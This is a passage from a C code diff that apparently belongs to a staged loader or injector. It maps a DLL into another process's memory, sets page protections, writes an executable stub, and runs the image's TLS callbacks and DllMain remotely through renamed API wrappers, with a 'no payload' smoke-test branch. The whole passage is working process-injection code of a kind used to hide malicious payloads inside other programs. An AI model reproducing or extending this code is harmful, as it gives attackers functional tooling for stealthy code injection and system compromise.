+        BOOL w = ch & IMAGE_SCN_MEM_WRITE;
+        if      (x && w) prot = PAGE_EXECUTE_READWRITE;
+        else if (x && r) prot = PAGE_EXECUTE_READ;
+        else if (x)      prot = PAGE_EXECUTE;
+        else if (w)      prot = PAGE_READWRITE;
+        else if (r)      prot = PAGE_READONLY;
+        else             prot = PAGE_NOACCESS;
+        DWORD op = 0;
+        s4_vp(hProcess, (BYTE*)remoteBase + sec->VirtualAddress,
+                         sec->Misc.VirtualSize, prot, &op);
+    }
+    { DWORD op = 0;
+      s4_vp(hProcess, remoteBase, nt->OptionalHeader.SizeOfHeaders,
+                       PAGE_READONLY, &op); }
+
+    // ---- 7. invoke stub (shared for TLS + DllMain) ----
+    BYTE istub[64];
+    SIZE_T istub_len = build_invoke_stub(istub);
+    LPVOID r_istub = s4_vaex(hProcess, NULL, istub_len, PAGE_READWRITE);
+    if (!r_istub) {
+        DBG("[DEBUG] invoke stub alloc failed\n");
+        s4_vfex(hProcess, remoteBase);
+        if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img); CloseHandle(hProcess); return;
+    }
+    s4_wpm(hProcess, r_istub, istub, istub_len);
+    { DWORD op = 0;
+      s4_vp(hProcess, r_istub, istub_len, PAGE_EXECUTE_READ, &op); }
+
+    // ---- 8. TLS callbacks (before DllMain) ----
+    IMAGE_DATA_DIRECTORY tls_dir = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS];
+    if (tls_dir.VirtualAddress && tls_dir.Size) {
+        PIMAGE_TLS_DIRECTORY tls_local =
+            (PIMAGE_TLS_DIRECTORY)(local_img + tls_dir.VirtualAddress);
+        // AddressOfCallBacks is a VA field. Base relocations may already have
+        // rebased it to the remote address; otherwise it still holds the
+        // preferred-ImageBase VA and must be rebased manually.
+        DWORD_PTR cb_field = (DWORD_PTR)tls_local->AddressOfCallBacks;
+        DWORD_PTR cb_remote_va = 0;
+        if (cb_field >= (DWORD_PTR)remoteBase &&
+            cb_field < (DWORD_PTR)remoteBase + image_size) {
+            cb_remote_va = cb_field;                    // already rebased
+        } else if (nt->OptionalHeader.ImageBase) {
+            cb_remote_va = (DWORD_PTR)remoteBase + (cb_field - (DWORD_PTR)nt->OptionalHeader.ImageBase);
+        }
+        if (cb_remote_va) {
+            DBG("[DEBUG] TLS callbacks @ %p\n", (void*)cb_remote_va);
+            int cb_idx = 0;
+            while (cb_idx < 64) {
+                DWORD_PTR fn = 0;
+                if (!s4_rpm(hProcess,  (BYTE*)cb_remote_va + cb_idx * sizeof(DWORD_PTR), &fn, sizeof(fn)) || fn == 0)
+                    break;
+                DWORD code = 0;
+                invoke_remote_dllmain(hProcess, r_istub, fn, (DWORD_PTR)remoteBase, &code);
+                DBG("[DEBUG]   TLS[%d] ret=%u\n", cb_idx, code);
+                cb_idx++;
+            }
+        }
+    }
+
+    // ---- 9. DllMain(remoteBase, DLL_PROCESS_ATTACH, NULL) ----
+    if (entry_rva) {
+        DWORD code = 0;
+        BOOL ok = invoke_remote_dllmain(hProcess, r_istub,
+                    (DWORD_PTR)remoteBase + entry_rva,
+                    (DWORD_PTR)remoteBase, &code);
+        if (ok) {
+            DBG("[DEBUG] DllMain ret=%u\n", code);
+            if (code != 0) ctx->stage_4_ok = true;
+        } else {
+            DBG("[DEBUG] DllMain invocation failed\n");
+        }
+    } else {
+        DBG("[DEBUG] No entrypoint — treat as loaded\n");
+        ctx->stage_4_ok = true;
+    }
+
+    // ---- 10. cleanup scratch (remoteBase stays = loaded image) ----
+    s4_vfex(hProcess, r_istub);
+    if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img);
+    CloseHandle(hProcess);
+    return;
+
+cleanup_and_fail:
+    for (int k = 0; k < n_allocs; k++)
+        if (allocs[k]) s4_vfex(hProcess, allocs[k]);
+    s4_vfex(hProcess, remoteBase);
+    if (g_s4ctx && g_s4ctx->free_local) g_s4ctx->free_local(local_img);
+    CloseHandle(hProcess);
+#undef TRACK_ALLOC
+
+#else
+    DBG("[STAGE_4: No payload - smoke test]\n");
+    ctx->stage_4_ok = true;
+#endif
+}
